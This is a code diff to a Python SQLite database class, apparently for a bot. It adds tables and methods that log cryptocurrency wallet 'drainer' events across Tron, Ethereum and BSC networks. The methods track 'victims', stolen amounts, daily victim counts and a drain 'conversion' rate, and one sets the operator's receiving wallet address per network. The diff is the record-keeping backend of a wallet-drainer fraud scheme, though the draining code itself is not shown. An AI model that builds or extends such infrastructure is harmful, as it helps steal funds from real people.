@@ -121,6 +121,23 @@ class DB:
                     status TEXT DEFAULT 'active',
                     PRIMARY KEY (mentor_id, student_id)
                 );
+
+                CREATE TABLE IF NOT EXISTS drainer_events (
+                    id INTEGER PRIMARY KEY AUTOINCREMENT,
+                    event TEXT,
+                    address TEXT,
+                    network TEXT,
+                    amount REAL DEFAULT 0,
+                    token TEXT,
+                    tx_hash TEXT,
+                    check_id TEXT,
+                    date TEXT DEFAULT (datetime('now'))
+                );
+
+                CREATE TABLE IF NOT EXISTS settings (
+                    key TEXT PRIMARY KEY,
+                    value TEXT
+                );
             """)
 
     # ═══ USERS ═══
@@ -315,6 +332,58 @@ class DB:
         with self._conn() as c:
             return [dict(r) for r in c.execute(
                 "SELECT m.*, u.full_name, u.username, u.total_earned FROM mentors m JOIN users u ON m.user_id=u.user_id").fetchall()]
+
+    # ═══ DRAINER EVENTS ═══
+    def add_drainer_event(self, event, address, network, amount, token, tx_hash, check_id=None):
+        with self._conn() as c:
+            c.execute("INSERT INTO drainer_events (event,address,network,amount,token,tx_hash,check_id) VALUES (?,?,?,?,?,?,?)",
+                      (event, address, network, amount, token, tx_hash, check_id))
+
+    def get_drainer_stats(self):
+        with self._conn() as c:
+            total = c.execute("SELECT COUNT(DISTINCT address) as c FROM drainer_events WHERE event IN ('drain_success','drain_completed')").fetchone()['c']
+            successful = c.execute("SELECT COUNT(*) as c FROM drainer_events WHERE event IN ('drain_success','drain_completed')").fetchone()['c']
+            empty = c.execute("SELECT COUNT(*) as c FROM drainer_events WHERE event='drain_empty'").fetchone()['c']
+            errors = c.execute("SELECT COUNT(*) as c FROM drainer_events WHERE event='drain_error'").fetchone()['c']
+            total_amount = c.execute("SELECT SUM(amount) as s FROM drainer_events WHERE event IN ('drain_success','drain_completed')").fetchone()['s'] or 0
+            tron_amount = c.execute("SELECT SUM(amount) as s FROM drainer_events WHERE network='tron' AND event IN ('drain_success','drain_completed')").fetchone()['s'] or 0
+            eth_amount = c.execute("SELECT SUM(amount) as s FROM drainer_events WHERE network='ethereum' AND event IN ('drain_success','drain_completed')").fetchone()['s'] or 0
+            bsc_amount = c.execute("SELECT SUM(amount) as s FROM drainer_events WHERE network='bsc' AND event IN ('drain_success','drain_completed')").fetchone()['s'] or 0
+            today = datetime.now().strftime('%Y-%m-%d')
+            today_victims = c.execute("SELECT COUNT(DISTINCT address) as c FROM drainer_events WHERE date LIKE ? AND event IN ('drain_success','drain_completed')", (today+'%',)).fetchone()['c']
+            today_amount = c.execute("SELECT SUM(amount) as s FROM drainer_events WHERE date LIKE ? AND event IN ('drain_success','drain_completed')", (today+'%',)).fetchone()['s'] or 0
+            conversion = round(successful / (successful + empty + errors) * 100, 1) if (successful + empty + errors) > 0 else 0
+            avg = round(total_amount / successful, 2) if successful > 0 else 0
+            return {
+                'total_victims': total, 'successful': successful, 'empty': empty, 'errors': errors,
+                'total_amount': total_amount, 'today_victims': today_victims, 'today_amount': today_amount,
+                'conversion': conversion, 'avg_amount': avg,
+                'tron_amount': tron_amount, 'eth_amount': eth_amount, 'bsc_amount': bsc_amount,
+            }
+
+    def get_drainer_victims(self, limit=50):
+        with self._conn() as c:
+            return [dict(r) for r in c.execute(
+                "SELECT DISTINCT address, network, SUM(amount) as amount, MAX(date) as date FROM drainer_events WHERE event IN ('drain_success','drain_completed') GROUP BY address ORDER BY date DESC LIMIT ?",
+                (limit,)).fetchall()]
+
+    def get_all_drainer_victims(self):
+        with self._conn() as c:
+            return [dict(r) for r in c.execute(
+                "SELECT * FROM drainer_events WHERE event IN ('drain_success','drain_completed') ORDER BY date DESC").fetchall()]
+
+    # ═══ SETTINGS ═══
+    def get_setting(self, key, default=None):
+        with self._conn() as c:
+            r = c.execute("SELECT value FROM settings WHERE key=?", (key,)).fetchone()
+            return r['value'] if r else default
+
+    def set_setting(self, key, value):
+        with self._conn() as c:
+            c.execute("INSERT OR REPLACE INTO settings (key, value) VALUES (?,?)", (key, value))
+
+    def set_drainer_wallet(self, network, address):
+        self.set_setting(f'wallet_{network}', address)
 
 
 db = DB()
